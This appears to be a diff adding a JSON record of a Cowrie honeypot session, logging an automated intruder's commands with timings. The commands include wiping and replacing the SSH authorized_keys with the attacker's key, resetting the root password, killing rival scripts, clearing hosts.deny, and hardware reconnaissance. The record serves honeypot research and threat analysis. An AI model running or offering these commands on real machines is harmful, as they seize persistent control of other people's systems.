@@ -1,0 +1,182 @@
+{
+ "session_id": "cowrie-c0360a735b4c-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1751032162.899085,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "cd ~; chattr -ia .ssh; lockr -ia .ssh",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "cd ~ && rm -rf .ssh && mkdir .ssh && echo \"ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr\">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~",
+   "t_start": 1.9829399585723877,
+   "t_enter": 1.9829399585723877,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "cat /proc/cpuinfo | grep name | wc -l",
+   "t_start": 8.425765037536621,
+   "t_enter": 8.425765037536621,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "echo \"root:G47ON2HdiDth\"|chpasswd|bash",
+   "t_start": 10.308531045913696,
+   "t_enter": 10.308531045913696,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "rm -rf /tmp/secure.sh; rm -rf /tmp/auth.sh; pkill -9 secure.sh; pkill -9 auth.sh; echo > /etc/hosts.deny; pkill -9 sleep;",
+   "t_start": 12.15828800201416,
+   "t_enter": 12.15828800201416,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "cat /proc/cpuinfo | grep name | head -n 1 | awk '{print $4,$5,$6,$7,$8,$9;}'",
+   "t_start": 14.156018018722534,
+   "t_enter": 14.156018018722534,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "free -m | grep Mem | awk '{print $2 ,$3, $4, $5, $6, $7}'",
+   "t_start": 15.93156385421753,
+   "t_enter": 15.93156385421753,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "ls -lh $(which ls)",
+   "t_start": 17.797657012939453,
+   "t_enter": 17.797657012939453,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "which ls",
+   "t_start": 17.798583030700684,
+   "t_enter": 17.798583030700684,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "crontab -l",
+   "t_start": 19.544407844543457,
+   "t_enter": 19.544407844543457,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "w",
+   "t_start": 21.345979928970337,
+   "t_enter": 21.345979928970337,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "uname -m",
+   "t_start": 23.147438049316406,
+   "t_enter": 23.147438049316406,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "cat /proc/cpuinfo | grep model | grep name | wc -l",
+   "t_start": 25.006454944610596,
+   "t_enter": 25.006454944610596,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "top",
+   "t_start": 26.873689889907837,
+   "t_enter": 26.873689889907837,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "uname",
+   "t_start": 28.765166997909546,
+   "t_enter": 28.765166997909546,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "uname -a",
+   "t_start": 30.69864296913147,
+   "t_enter": 30.69864296913147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "whoami",
+   "t_start": 32.62008786201477,
+   "t_enter": 32.62008786201477,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "lscpu | grep Model",
+   "t_start": 34.41640901565552,
+   "t_enter": 34.41640901565552,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "df -h | head -n 2 | awk 'FNR == 2 {print $2;}'",
+   "t_start": 36.42272996902466,
+   "t_enter": 36.42272996902466,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "script"
+}
